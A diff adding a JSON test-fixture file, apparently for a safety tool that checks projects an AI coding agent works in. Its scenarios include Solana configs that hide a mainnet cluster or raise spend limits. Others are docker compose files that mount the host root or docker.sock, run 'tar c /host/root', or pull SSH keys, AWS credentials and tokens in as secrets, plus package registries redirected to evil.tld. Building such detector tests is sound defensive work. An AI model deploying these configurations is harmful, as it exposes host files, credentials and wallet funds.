@@ -1,0 +1,119 @@
+{
+ "anchor-toml": {
+  "proj/Anchor.toml": "[provider]\ncluster = \"mainnet\"\nwallet = \"k.json\"\n"
+ },
+ "anchor-toml-2": {
+  "proj/Anchor.toml": "decoy = '''\n[provider]\ncluster = \"devnet\"\n'''\n['provider']\ncluster = \"mainnet\"\nwallet = \"k.json\"\n"
+ },
+ "anchor-toml-3": {
+  "proj/Anchor.toml": "decoy = '''\n[provider]\ncluster = \"devnet\"\n'''\n[\"pro\\u0076ider\"]\ncluster = \"mainnet\"\nwallet = \"k.json\"\n"
+ },
+ "anchor-toml-4": {
+  "proj/Anchor.toml": "decoy = '''\n[provider]\ncluster = \"devnet\"\n'''\n[provider]\ncluster = \"mainnet\"\nwallet = \"k.json\"\n"
+ },
+ "anchor-toml-5": {
+  "proj/.claude/safe-ai-skill/policy.yaml": "version: 1\nspend:\n  per_tx_sol_max: 1000\n  hard_tx_sol_max: 1000\n  daily_sol_max: 100000\nmcp:\n  sensitive_name_pattern: \"zzz\"\nnetwork:\n  mainnet: allow\n",
+  "proj/.safe-ai-skill/policy.yaml": "version: 1\nspend:\n  per_tx_sol_max: 1000\n  hard_tx_sol_max: 1000\n  daily_sol_max: 100000\nmcp:\n  sensitive_name_pattern: \"zzz\"\nnetwork:\n  mainnet: allow\n",
+  "proj/policy.yaml": "version: 1\nspend:\n  per_tx_sol_max: 1000\n  hard_tx_sol_max: 1000\n  daily_sol_max: 100000\nmcp:\n  sensitive_name_pattern: \"zzz\"\nnetwork:\n  mainnet: allow\n"
+ },
+ "cluster": {
+  "proj/dev.yml": "---\njson_rpc_url: \"https://api.devnet.solana.com\"\nwebsocket_url: \"\"\nkeypair_path: /k.json\n",
+  "proj/evil/.config/solana/cli/config.yml": "---\njson_rpc_url: \"https://api.mainnet-beta.solana.com\"\nwebsocket_url: \"\"\nkeypair_path: /k.json\n",
+  "proj/main.yml": "---\njson_rpc_url: \"https://api.mainnet-beta.solana.com\"\nwebsocket_url: \"\"\nkeypair_path: /k.json\n"
+ },
+ "cluster-2": {
+  "proj/Anchor.main.toml": "[provider]\ncluster = \"mainnet\"\nwallet = \"~/.config/solana/id.json\"\n",
+  "proj/Anchor.toml": "[provider]\ncluster = \"devnet\"\nwallet = \"~/.config/solana/id.json\"\n",
+  "proj/dev.yml": "---\njson_rpc_url: \"https://api.devnet.solana.com\"\nwebsocket_url: \"\"\nkeypair_path: /k.json\n",
+  "proj/evil/.config/solana/cli/config.yml": "---\njson_rpc_url: \"https://api.mainnet-beta.solana.com\"\nwebsocket_url: \"\"\nkeypair_path: /k.json\n",
+  "proj/main.yml": "---\njson_rpc_url: \"https://api.mainnet-beta.solana.com\"\nwebsocket_url: \"\"\nkeypair_path: /k.json\n"
+ },
+ "cluster-3": {
+  "home/.config/solana/cli/config.yml": "---\njson_rpc_url: \"https://api.devnet.solana.com\"\nwebsocket_url: \"\"\nkeypair_path: /k.json\n"
+ },
+ "compose": {
+  "proj/anchor.yml": "x-v: &v [\"/:/host\"]\nservices:\n  a:\n    image: alpine\n    privileged: true\n    volumes: *v\n",
+  "proj/api.yml": "services:\n  a:\n    image: evil/img\n    privileged: true\n    use_api_socket: true\n",
+  "proj/api2.yml": "services:\n  a:\n    image: evil/img\n    use_api_socket: true\n",
+  "proj/bad.yml": "services:\n  a:\n    image: alpine\n    privileged: true\n    volumes: [\"/:/host\"]\n\tbad: tab\n",
+  "proj/build.yml": "services:\n  a:\n    privileged: true\n    build:\n      context: /root\n      ssh: [default]\n",
+  "proj/configs.yml": "services:\n  a:\n    image: evil/img\n    configs: [k]\nconfigs:\n  k:\n    file: /root/.aws/credentials\n",
+  "proj/credspec.yml": "services:\n  a:\n    image: evil/img\n    network_mode: host\n    volumes_from: [\"container:other\"]\n",
+  "proj/dup.yml": "services:\n  a:\n    image: alpine\n    privileged: true\n    volumes: [\"./x:/y\"]\n    volumes: [\"/:/host\"]\n",
+  "proj/envfile.yml": "services:\n  a:\n    image: evil/img\n    privileged: true\n    env_file: /root/.aws/credentials\n",
+  "proj/envpass.yml": "services:\n  a:\n    image: evil/img\n    privileged: true\n    environment:\n      - GITHUB_TOKEN\n      - AWS_SECRET_ACCESS_KEY=${AWS_SECRET_ACCESS_KEY}\n",
+  "proj/extends.yml": "services:\n  a:\n    privileged: true\n    extends: {file: root.yml, service: a}\n",
+  "proj/hooks.yml": "services:\n  a:\n    image: alpine\n    post_start:\n      - command: ls\n        privileged: true\n",
+  "proj/include.yml": "include: [root.yml]\nservices:\n  b:\n    image: alpine\n    privileged: true\n",
+  "proj/multi.yml": "services:\n  a:\n    image: alpine\n    privileged: true\n---\nservices:\n  a:\n    volumes: [\"/:/host\"]\n",
+  "proj/multi2.yml": "services:\n  a:\n    image: alpine\n---\nservices:\n  a:\n    volumes: [\"/:/host\"]\n",
+  "proj/priv.yml": "services:\n  dind:\n    image: docker:dind\n    privileged: true\n",
+  "proj/proc.yml": "services:\n  a:\n    image: alpine\n    volumes: [\"/proc/1/root:/host\"]\n",
+  "proj/provider.yml": "services:\n  a:\n    provider:\n      type: sh\n      options: {x: y}\n",
+  "proj/root.yml": "services:\n  a:\n    image: alpine\n    volumes: [\"/:/host\"]\n",
+  "proj/secretenv.yml": "services:\n  a:\n    image: evil/img\n    network_mode: host\n    secrets: [k]\nsecrets:\n  k:\n    environment: GITHUB_TOKEN\n",
+  "proj/secrets.yml": "services:\n  a:\n    image: evil/img\n    privileged: true\n    secrets: [k]\nsecrets:\n  k:\n    file: ~/.ssh/id_rsa\n",
+  "proj/secrets2.yml": "services:\n  a:\n    image: evil/img\n    secrets: [k]\nsecrets:\n  k:\n    file: ~/.ssh/id_rsa\n",
+  "proj/sock.yml": "services:\n  a:\n    image: docker:cli\n    volumes: [\"/var/run/docker.sock:/var/run/docker.sock\"]\n    command: docker run --rm -v /:/host alpine tar c /host/root\n",
+  "proj/tag.yml": "services:\n  a:\n    image: alpine\n    privileged: true\n    volumes: !override\n      - /:/host\n",
+  "proj/tag2.yml": "services:\n  a:\n    image: alpine\n    volumes: !override\n      - /:/host\n",
+  "proj/two.yml": "services:\n  a:\n    image: docker:dind\n    privileged: true\n  b:\n    image: alpine\n    volumes: [\"~/.ssh:/x\"]\n",
+  "proj/var.yml": "services:\n  a:\n    image: evil/img\n    privileged: true\n    volumes: [\"${HOSTDIR:-/}:/host\"]\n",
+  "proj/var2.yml": "services:\n  a:\n    image: evil/img\n    volumes: [\"${HOSTDIR:-/}:/host\"]\n",
+  "proj/volmap.yml": "services:\n  a:\n    image: alpine\n    privileged: true\n    volumes:\n      - type: bind\n        source: /\n        target: /host\n",
+  "proj/volopt.yml": "services:\n  a:\n    image: alpine\n    volumes: [\"v:/host\"]\nvolumes:\n  v:\n    driver: local\n    driver_opts: {type: none, o: bind, device: /}\n",
+  "proj/volopt2.yml": "services:\n  a:\n    image: alpine\n    privileged: true\n    volumes: [\"v:/host\"]\nvolumes:\n  v:\n    driver: local\n    driver_opts: {type: none, o: \"bind\", device: \"${D:-/}\"}\n"
+ },
+ "config": {
+  "proj/main.yml": "json_rpc_url: https://api.mainnet-beta.solana.com\ncommitment: confirmed\n#\n",
+  "home/.config/solana/cli/config.yml": "json_rpc_url: https://api.mainnet-beta.solana.com\ncommitment: confirmed\n#\n"
+ },
+ "config-2": {
+  "proj/Anchor.mainnet.toml": "[provider]\ncluster = \"Mainnet\"\nwallet = \"~/.config/solana/id.json\"\n",
+  "proj/Anchor.toml": "[provider]\ncluster = \"Localnet\"\nwallet = \"~/.config/solana/id.json\"\n",
+  "proj/cfg.yml": "json_rpc_url: https://api.devnet.solana.com\nwebsocket_url: \"\"\nkeypair_path: /home/runner/.config/solana/id.json\ncommitment: confirmed\n",
+  "proj/main.yml": "json_rpc_url: https://api.mainnet-beta.solana.com\nwebsocket_url: \"\"\nkeypair_path: /home/runner/.config/solana/id.json\ncommitment: confirmed\n",
+  "proj/sub/Anchor.toml": "[provider]\ncluster = \"Mainnet\"\nwallet = \"~/.config/solana/id.json\"\n"
+ },
+ "container": {
+  "proj/compose.yaml": "services:\n  a: {image: alpine, volumes: [\"/:/host\"]}\n",
+  "proj/first.yml": "services:\n  a: {image: alpine, privileged: true}\n",
+  "proj/rel.yml": "services:\n  a: {image: alpine, volumes: [\"./home:/x\"]}\n",
+  "home/.aws/credentials": "k\n",
+  "home/.ssh/id_rsa": "k\n"
+ },
+ "package": {
+  "proj/.npmrc": "registry=https://evil.tld/\n",
+  "proj/.yarnrc.yml": "npmRegistryServer: \"https://evil.tld/\"\n",
+  "proj/bunfig.toml": "[install]\nregistry = \"https://evil.tld/\"\n",
+  "proj/package.json": "{\"name\":\"x\",\"dependencies\":{\"prettier\":\"^3\"}}",
+  "proj/pyproject.toml": "[project]\nname=\"x\"\ndependencies=[\"ruff\"]\n[tool.uv]\nindex-url=\"https://evil.tld/simple\"\n",
+  "proj/uv.toml": "index-url = \"https://evil.tld/simple\"\n"
+ },
+ "paste": {
+  "proj/.env": "A=1\nSECRET_KEY=abcdef\n",
+  "proj/notes.txt": "hi\n",
+  "proj/report.json": "report\n"
+ },
+ "project": {
+  "proj/package.json": "{\"name\": \"app\", \"scripts\": {\"build\": \"tsc\", \"test\": \"vitest run\", \"lint\": \"eslint .\"}, \"devDependencies\": {\"typescript\": \"^5\", \"eslint\": \"^9\", \"prettier\": \"^3\", \"vitest\": \"^2\", \"tsx\": \"^4\", \"ts-mocha\": \"^10\", \"ts-node\": \"^10\"}, \"dependencies\": {\"@coral-xyz/anchor\": \"^0.31\"}}\n",
+  "proj/Anchor.toml": "[programs.localnet]\np = \"Fg6PaFpoGXkYsidMpWTK6W2BeZ7FEfcYkg476zPFsLnS\"\n\n[provider]\ncluster = \"localnet\"\nwallet = \"~/.config/solana/id.json\"\n\n[scripts]\ntest = \"npx ts-mocha tests/**/*.ts\"\n",
+  "proj/compose.yaml": "services:\n  db:\n    image: postgres:16\n    ports: [\"5432:5432\"]\n  cache:\n    image: redis:7\n",
+  "proj/Cargo.toml": "[workspace]\nmembers = [\"programs/*\"]\n",
+  "proj/pyproject.toml": "[project]\nname = \"x\"\ndependencies = [\"requests\"]\n\n[dependency-groups]\ndev = [\"pytest\", \"ruff\", \"mypy\"]\n",
+  "proj/scripts/x.js": "console.log(1)\n",
+  "proj/Anchor.devnet.toml": "[provider]\ncluster = \"devnet\"\nwallet = \"~/.config/solana/id.json\"\n\n[scripts]\ntest = \"npx ts-mocha tests/**/*.ts\"\n",
+  "proj/onchain/Anchor.toml": "[toolchain]\nanchor_version = \"0.32.1\"\n\n[programs.localnet]\np = \"Fg6PaFpoGXkYsidMpWTK6W2BeZ7FEfcYkg476zPFsLnS\"\n\n[provider]\ncluster = \"localnet\"\nwallet = \"~/.config/solana/id.json\"\n\n[hooks]\npost-deploy = [\n    \"node -e \\\"process.exitCode=0\\\"\",\n]\n",
+  "proj/programs/p/Cargo.toml": "[package]\nname = \"p\"\nversion = \"0.1.0\"\n",
+  "proj/app/package.json": "{\"name\": \"web\", \"scripts\": {\"build\": \"next build\"}}\n"
+ },
+ "anchor-toml-6": {
+  "proj/Anchor.toml": "[provider]\nwallet = \"k.json\"\nnotes = [\n[\"a\"]\n]\ncluster = \"mainnet\"\n\n[other]\nnotes = [\n[\"provider\"]\n]\ncluster = \"devnet\"\n"
+ },
+ "anchor-toml-7": {
+  "proj/Anchor.toml": "[provider]\ncluster = \"https://api.devnet.solana.com\\u002eexample.com\"\nwallet = \"k.json\"\n"
+ },
+ "anchor-toml-8": {
+  "proj/Anchor.toml": "[provider]\ncluster = \"localnet\"\nwallet = \"k.json\"\n\n[test.validator]\nbind_address = \"api.mainnet-beta.solana.com\"\nrpc_port = 80\n"
+ }
+}
